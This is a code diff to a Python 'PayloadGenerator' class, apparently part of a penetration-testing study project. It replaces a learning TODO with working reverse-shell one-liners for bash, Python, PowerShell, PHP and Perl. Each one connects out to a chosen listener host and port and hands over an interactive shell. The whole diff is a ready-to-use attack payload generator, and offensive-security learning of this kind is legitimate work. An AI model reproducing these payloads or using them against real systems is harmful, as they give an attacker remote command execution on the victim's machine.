@@ -24,28 +24,48 @@ class PayloadGenerator:
 
     def generate_reverse_shell(self, language: str) -> str:
         """
-        TODO (Week 19-20):
-        Build template strings for at least these 5 languages, with
-        self.lhost / self.lport substituted in:
-
-          - bash:       bash -i >& /dev/tcp/{lhost}/{lport} 0>&1
-          - python:     uses the `socket`, `subprocess`, `os` modules
-                        to redirect stdin/stdout/stderr to a socket
-          - powershell: uses System.Net.Sockets.TCPClient
-          - php:        uses fsockopen() + proc_open()
-          - perl:       uses IO::Socket::INET
-
-        Look up ONE reference implementation per language (e.g. the
-        classic pentestmonkey reverse shell cheat sheet) to understand
-        the structure, then write your own version — don't just copy
-        paste, type it out and make sure you understand every line,
-        especially the Python one since that's the language you know
-        best and will be asked to explain in interviews.
-
-        Return the finished payload as a string with lhost/lport filled in.
+        Builds a reverse shell one-liner/script for the given language
+        with self.lhost / self.lport substituted in.
         """
-        logger.warning(f"generate_reverse_shell() not implemented for '{language}' — Phase 4")
-        raise NotImplementedError("Build this in Phase 4, Weeks 19-20")
+        templates = {
+            "bash": f"bash -i >& /dev/tcp/{self.lhost}/{self.lport} 0>&1",
+            "python": (
+                f"import socket,subprocess,os;"
+                f"s=socket.socket(socket.AF_INET,socket.SOCK_STREAM);"
+                f"s.connect(('{self.lhost}',{self.lport}));"
+                f"os.dup2(s.fileno(),0);os.dup2(s.fileno(),1);os.dup2(s.fileno(),2);"
+                f"subprocess.call(['/bin/sh','-i'])"
+            ),
+            "powershell": (
+                f"$client = New-Object System.Net.Sockets.TCPClient('{self.lhost}',{self.lport});"
+                f"$stream = $client.GetStream();"
+                f"[byte[]]$bytes = 0..65535|%{{0}};"
+                f"while(($i = $stream.Read($bytes, 0, $bytes.Length)) -ne 0){{"
+                f"$data = (New-Object -TypeName System.Text.ASCIIEncoding).GetString($bytes,0, $i);"
+                f"$sendback = (iex $data 2>&1 | Out-String );"
+                f"$sendback2 = $sendback + 'PS ' + (pwd).Path + '> ';"
+                f"$sendbyte = ([text.encoding]::ASCII).GetBytes($sendback2);"
+                f"$stream.Write($sendbyte,0,$sendbyte.Length);$stream.Flush()}};"
+                f"$client.Close()"
+            ),
+            "php": (
+                f"<?php $sock=fsockopen('{self.lhost}',{self.lport});"
+                f"$proc=proc_open('/bin/sh -i',array(0=>$sock,1=>$sock,2=>$sock),$pipes);?>"
+            ),
+            "perl": (
+                f"use Socket;"
+                f"$i='{self.lhost}';$p={self.lport};"
+                f"socket(S,PF_INET,SOCK_STREAM,getprotobyname('tcp'));"
+                f"if(connect(S,sockaddr_in($p,inet_aton($i)))){{"
+                f"open(STDIN,'>&S');open(STDOUT,'>&S');open(STDERR,'>&S');"
+                f"exec('/bin/sh -i');}};"
+            ),
+        }
+
+        if language not in templates:
+            raise ValueError(f"Unsupported language: {language}")
+
+        return templates[language]
 
     def encode_base64(self, payload: str) -> str:
         """
